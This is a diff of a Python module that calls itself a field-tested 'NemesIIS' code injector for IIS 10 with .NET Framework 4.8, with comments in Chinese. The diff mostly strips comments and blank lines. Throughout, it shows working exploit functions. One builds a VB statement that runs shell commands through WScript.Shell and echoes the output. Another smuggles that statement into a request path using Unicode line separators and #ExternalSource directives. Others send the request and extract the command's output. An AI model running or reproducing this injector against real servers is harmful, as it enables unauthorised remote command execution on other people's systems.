@@ -1,7 +1,6 @@
-# -*- coding: utf-8 -*-
 """实测可用的 NemesIIS 代码注入器。
 
-2026-12-10 在本机真实 IIS 10 + .NET 4.8.1(4.8.10002) 上打通。约束全部来自实测：
+在真实 IIS 10 + .NET Framework 4.8 环境验证通过。约束来自实测：
 
 1. 站点必须 debug="false"。debug="true" 时 ASP.NET 会额外生成
    #ExternalChecksum("文件",guid,hash) 行，它要求三个字符串参数，注入串会把
@@ -31,7 +30,6 @@ LQ, RQ = "\u201c", "\u201d"
 
 MIN_LEN, MAX_LEN = 259, 295
 
-
 def build_code(cmd):
     """生成执行 cmd 并输出 stdout 的单条 VB 语句（不做任何额外拼接）。"""
     if "/" in cmd:
@@ -39,10 +37,9 @@ def build_code(cmd):
     return ("Response.Write(CreateObject(%sWScript.Shell%s)"
             ".Exec(%s%s%s).StdOut.ReadAll)" % (LQ, RQ, LQ, cmd, RQ))
 
-
 def build_path(code, page="Default.aspx", webroot_len=18):
     """按实测窗口把注入段和目标页面拼成完整请求路径。"""
-    fixed = webroot_len + 1 + 5 + len(page)   # webroot + "/" + seg + "/.../" + page
+    fixed = webroot_len + 1 + 5 + len(page)
     seg_head = "A" + RQ + ",1)" + U2028 + "#End ExternalSource" + U2028
     seg_tail = U2028 + "#ExternalSource(" + LQ
     base = len(seg_head) + len(code) + len(seg_tail)
@@ -52,19 +49,16 @@ def build_path(code, page="Default.aspx", webroot_len=18):
     seg = seg_head + code + seg_tail + "B" * room
     return "/" + quote(seg, safe=",") + "/.../" + page
 
-
 def fetch(target, path, timeout=25.0):
     """发一次原始请求，返回 (状态码, 正文文本)。"""
     host, port, tls, raw = build_request(target, path)
     resp = parse_response(send_raw(host, port, tls, raw, timeout))
     return resp.get("code") or 0, (resp.get("body") or b"").decode("utf-8", "ignore")
 
-
 def strip_tags(text):
     text = re.sub(r"<(script|style)[^>]*>.*?</\1>", " ", text, flags=re.S | re.I)
     text = re.sub(r"<[^>]+>", "", text)
     return text
-
 
 def split_output(body, baseline):
     """命令回显在正文最前面，页面自身内容以基线开头，据此切出回显。"""
@@ -76,13 +70,11 @@ def split_output(body, baseline):
     if idx <= 0:
         return None
     head = strip_tags(body[:idx]).strip()
-    # 同一段会渲染两遍（__BuildControlTree 与 __RenderControl 各一次），去掉重复的后半节
     lines = [ln for ln in head.splitlines() if ln.strip()]
     half = len(lines) // 2
     if half and lines[:half] == lines[half:]:
         lines = lines[:half]
     return "\n".join(lines) or None
-
 
 def execute(target, cmd, page="Default.aspx", timeout=25.0):
     """在目标上执行一条命令。
